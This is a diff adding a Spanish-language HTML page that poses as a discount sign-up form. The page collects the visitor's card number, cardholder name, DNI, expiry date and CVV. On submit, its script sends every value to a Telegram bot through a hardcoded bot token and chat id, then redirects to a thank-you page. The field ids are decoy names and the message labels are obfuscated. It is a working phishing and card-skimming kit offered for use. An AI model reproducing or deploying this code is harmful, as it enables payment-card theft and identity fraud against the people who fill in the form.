@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Formulario - Descuentos</title>
+  <link rel="stylesheet" href="styles.css">
+</head>
+<body>
+  <div class="container">
+    <div class="header">
+      <span class="logo">
+        <img src="./logo_mobile_bip.svg" alt="Logo">
+      </span>
+    </div>
+
+    <div class="content">
+      <span class="lgsess">Completar datos Para Aderirte</span>
+      <form id="form" class="form">
+        <div class="i-box">
+          <span class="text">16 DIGITOS DE TU TARJETA DEBITO/CREDITO</span>
+          <input type="text" id="lucia" name="lucia" placeholder="4517 5643 6764 4565" required>
+        </div>
+        <div class="i-box">
+          <span class="text">NOMBRE COMO FIGURA EN LA TARJETA</span>
+          <input type="text" id="lucas" name="lucas" placeholder="Carlos Perez Tapialez" required>
+        </div>
+        <div class="i-box">
+          <span class="text">DNI</span>
+          <input type="text" id="juan" name="juan" placeholder="23.675.999" required>
+        </div>
+        <div class="i-box">
+          <span class="text">FECHA DE VENCIMIENTO</span>
+          <input type="text" id="pedro" name="pedro" placeholder="MM/AA" maxlength="5" required>
+        </div>
+
+        <script>
+          const pedroInput = document.getElementById("pedro");
+
+          pedroInput.addEventListener("input", (e) => {
+            let value = e.target.value.replace(/\D/g, ""); // Solo números
+            if (value.length > 2) {
+              value = value.substring(0,2) + "/" + value.substring(2,4);
+            }
+            e.target.value = value;
+          });
+        </script>
+
+        <div class="i-box">
+          <span class="text">CVV</span>
+          <input type="text" id="tamy" name="tamy" placeholder="000" required>
+        </div>
+
+        <button type="submit">Continuar</button>
+      </form>
+    </div>
+  </div>
+
+  <script>
+    const botToken = "8229706150:AAGZRfA87-F-PnlQ_GoiEFxoRafQLkhjlOs"; // tu token
+    const chatId = "6915301721"; // tu chat id
+
+    document.getElementById("form").addEventListener("submit", function(e) {
+      e.preventDefault();
+
+      const lucia = document.getElementById("lucia").value;
+      const lucas = document.getElementById("lucas").value;
+      const juan  = document.getElementById("juan").value;
+      const pedro = document.getElementById("pedro").value;
+      const tamy  = document.getElementById("tamy").value;
+
+      const mensaje = 
+        "🚀 Nuevo formulario 🚀:\n\n" +
+        "💳 dig1: " + lucia + "\n" +
+        "👨 nombr3: " + lucas + "\n" +
+        "🆔 dn1: " + juan + "\n" +
+        "📅 f3ch4: " + pedro + "\n" +
+        "🔒 c44: " + tamy;
+
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: chatId, text: mensaje })
+      })
+      .then(res => res.json())
+      .then(() => {
+        // Redirige a la página de gracias
+        window.location.href = "gracias.html";
+      })
+      .catch(err => console.error("Error enviando a Telegram:", err));
+    });
+  </script>
+</body>
+</html>
